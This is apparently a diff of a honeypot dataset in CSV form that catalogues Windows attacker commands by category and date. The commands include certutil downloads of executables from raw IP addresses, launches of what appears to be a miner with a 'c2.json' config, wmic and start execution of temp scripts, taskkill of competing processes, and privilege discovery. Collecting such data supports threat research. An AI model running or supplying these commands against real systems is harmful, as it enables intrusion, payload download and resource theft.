 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\wb9b05.cmd""",execution,1,1,2026-12-23,2026-12-23,llm
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\wbbb03.cmd""",execution,1,1,2026-12-23,2026-12-23,llm
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\wbc4da.cmd""",execution,1,1,2026-12-26,2026-12-26,llm
+"%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\wbf5c4.cmd""",execution,1,1,2026-12-27,2026-12-27,llm
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\wc3e95.cmd""",execution,1,1,2026-12-23,2026-12-23,llm
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\wc4052.cmd""",execution,1,1,2026-12-26,2026-12-26,llm
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\wcf7da.cmd""",execution,1,1,2026-12-23,2026-12-23,llm
@@ -6951,7 +6960,9 @@ C:\Windows\Temp\dt_mcb.exe 192.3.73.153 443 NIcbiUZy.jpg nVSZQBC9fEIzCz3w7lkORoz
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w2625d.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w26502.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w27ff8.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w2c13d.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w31dc3.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-23,2026-12-23,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w3347d.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w350f8.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w3521b.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-23,2026-12-23,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w35696.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
@@ -6972,11 +6983,13 @@ C:\Windows\Temp\dt_mcb.exe 192.3.73.153 443 NIcbiUZy.jpg nVSZQBC9fEIzCz3w7lkORoz
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w602cb.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w68def.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w6cae0.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w73744.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w77d72.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w780cc.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w785cb.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w78604.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w7d585.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w7e21d.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w7e22d.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w7f2e5.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w7f31e.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
@@ -6993,10 +7006,12 @@ C:\Windows\Temp\dt_mcb.exe 192.3.73.153 443 NIcbiUZy.jpg nVSZQBC9fEIzCz3w7lkORoz
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wa7756.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wa7c85.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wa8e92.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wadf9d.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wb9786.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-23,2026-12-23,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wb9b05.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-23,2026-12-23,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wbbb03.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-23,2026-12-23,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wbc4da.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wbf5c4.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wc34f7.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-23,2026-12-23,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wc3e95.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-23,2026-12-23,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wc4052.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
@@ -7025,7 +7040,6 @@ certutil -urlcache -f http://192.3.73.153/zdl/w3_mcbuilder.exe C:\Windows\Temp\d
 certutil -urlcache -f https://192.3.73.153/zdl/probe.txt C:\Windows\Temp\prh.txt 2>&1 & rem xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx,download,1,1,2026-12-24,2026-12-24,canned
 certutil -urlcache -split -f http://113.197.36.38/images/SyncHost.exe C:\Windows\Temp\_dl.tmp,download,1,1,2026-12-24,2026-12-24,canned
 certutil -urlcache -split -f http://211.37.175.23/images/SyncHost.exe C:\Windows\Temp\_dl.tmp,download,1,1,2026-12-24,2026-12-24,canned
-certutil -urlcache -split -f http://212.33.201.61/images/SyncHost.exe C:\Windows\Temp\SyncHost.exe,download,1,1,2026-12-27,2026-12-27,canned
 certutil -urlcache -split -f https://13.192.62.66/images/SyncHost.exe C:\Windows\Temp\_dl.tmp,download,1,1,2026-12-25,2026-12-25,canned
 certutil -urlcache -split -f https://49.249.195.51/images/SyncHost.exe C:\Windows\Temp\_dl.tmp,download,1,1,2026-12-25,2026-12-25,canned
 certutil -urlcache -split -f https://88.119.188.6/images/SyncHost.exe C:\Windows\Temp\_dl.tmp,download,1,1,2026-12-25,2026-12-25,canned
@@ -7367,6 +7381,8 @@ sc query spooler > C:\Windows\Temp\na80ac7a8.txt 2>&1,other,1,1,2026-12-25,2026-
 set /a 326*258&whoami,discovery,1,1,2026-12-27,2026-12-27,canned
 set /a 364*651&whoami,discovery,1,1,2026-12-27,2026-12-27,canned
 set /a 468*358&whoami,discovery,1,1,2026-12-27,2026-12-27,canned
+set /a 507*718&whoami,discovery,1,1,2026-12-27,2026-12-27,canned
+set /a 517*329&whoami,discovery,1,1,2026-12-27,2026-12-27,canned
 set /a 649*512&whoami,discovery,1,1,2026-12-27,2026-12-27,canned
 "start """" /b ""%TEMP%\w00761.cmd""",other,1,1,2026-12-23,2026-12-23,canned
 "start """" /b ""%TEMP%\w03511.cmd""",other,1,1,2026-12-26,2026-12-26,canned
@@ -7379,6 +7395,7 @@ set /a 649*512&whoami,discovery,1,1,2026-12-27,2026-12-27,canned
 "start """" /b ""%TEMP%\w2625d.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\w27ff8.cmd""",other,1,1,2026-12-27,2026-12-27,canned
 "start """" /b ""%TEMP%\w31dc3.cmd""",other,1,1,2026-12-23,2026-12-23,canned
+"start """" /b ""%TEMP%\w3347d.cmd""",other,1,1,2026-12-27,2026-12-27,canned
 "start """" /b ""%TEMP%\w35696.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\w36120.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\w38092.cmd""",other,1,1,2026-12-26,2026-12-26,canned
@@ -7394,6 +7411,7 @@ set /a 649*512&whoami,discovery,1,1,2026-12-27,2026-12-27,canned
 "start """" /b ""%TEMP%\w780cc.cmd""",other,1,1,2026-12-27,2026-12-27,canned
 "start """" /b ""%TEMP%\w785cb.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\w78604.cmd""",other,1,1,2026-12-26,2026-12-26,canned
+"start """" /b ""%TEMP%\w7e21d.cmd""",other,1,1,2026-12-27,2026-12-27,canned
 "start """" /b ""%TEMP%\w7e22d.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\w7f2e5.cmd""",other,1,1,2026-12-27,2026-12-27,canned
 "start """" /b ""%TEMP%\w7f31e.cmd""",other,1,1,2026-12-26,2026-12-26,canned
@@ -7407,10 +7425,12 @@ set /a 649*512&whoami,discovery,1,1,2026-12-27,2026-12-27,canned
 "start """" /b ""%TEMP%\wa7756.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\wa7c85.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\wa8e92.cmd""",other,1,1,2026-12-26,2026-12-26,canned
+"start """" /b ""%TEMP%\wadf9d.cmd""",other,1,1,2026-12-27,2026-12-27,canned
 "start """" /b ""%TEMP%\wb9786.cmd""",other,1,1,2026-12-23,2026-12-23,canned
 "start """" /b ""%TEMP%\wb9b05.cmd""",other,1,1,2026-12-23,2026-12-23,canned
 "start """" /b ""%TEMP%\wbbb03.cmd""",other,1,1,2026-12-23,2026-12-23,canned
 "start """" /b ""%TEMP%\wbc4da.cmd""",other,1,1,2026-12-26,2026-12-26,canned
+"start """" /b ""%TEMP%\wbf5c4.cmd""",other,1,1,2026-12-27,2026-12-27,canned
 "start """" /b ""%TEMP%\wc3e95.cmd""",other,1,1,2026-12-23,2026-12-23,canned
 "start """" /b ""%TEMP%\wc4052.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\wcf7da.cmd""",other,1,1,2026-12-23,2026-12-23,canned
@@ -7435,6 +7455,7 @@ taskkill /f /im w1a806.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w1c6b7.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w1c982.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w26502.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
+taskkill /f /im w2c13d.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w350f8.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w3521b.exe >nul 2>&1,other,1,1,2026-12-23,2026-12-23,canned
 taskkill /f /im w39a85.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
@@ -7446,6 +7467,7 @@ taskkill /f /im w5cce8.exe >nul 2>&1,other,1,1,2026-12-23,2026-12-23,canned
 taskkill /f /im w5cf8d.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w602cb.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w68def.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
+taskkill /f /im w73744.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w7d585.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w8a307.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w8c4a6.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
@@ -7477,6 +7499,7 @@ type \\DEN-FS-01.<honeypot>\Backup\site\Default.aspx > C:\Windows\Temp\o_n06mve.
 type \\DEN-FS-01.<honeypot>\Backup\site\Global.asax > C:\Windows\Temp\o_z092g9.txt 2>&1,other,1,1,2026-12-25,2026-12-25,canned
 where curl&where certutil&where powershell>C:\Windows\Temp\w2.txt,download,1,1,2026-12-26,2026-12-26,canned
 where curl&where certutil&where powershell>C:\Windows\Temp\w3.txt,download,1,1,2026-12-26,2026-12-26,canned
+whoami /priv | findstr /i Impersonate,discovery,1,1,2026-12-27,2026-12-27,canned
 whoami > C:\Windows\Temp\o_j0fqi5.txt 2>&1,discovery,1,1,2026-12-25,2026-12-25,canned
 whoami > C:\Windows\Temp\o_zo92j5.txt 2>&1,discovery,1,1,2026-12-25,2026-12-25,canned
 "wmic computersystem get domain,partofdomain,domainrole",discovery,1,1,2026-12-20,2026-12-20,llm
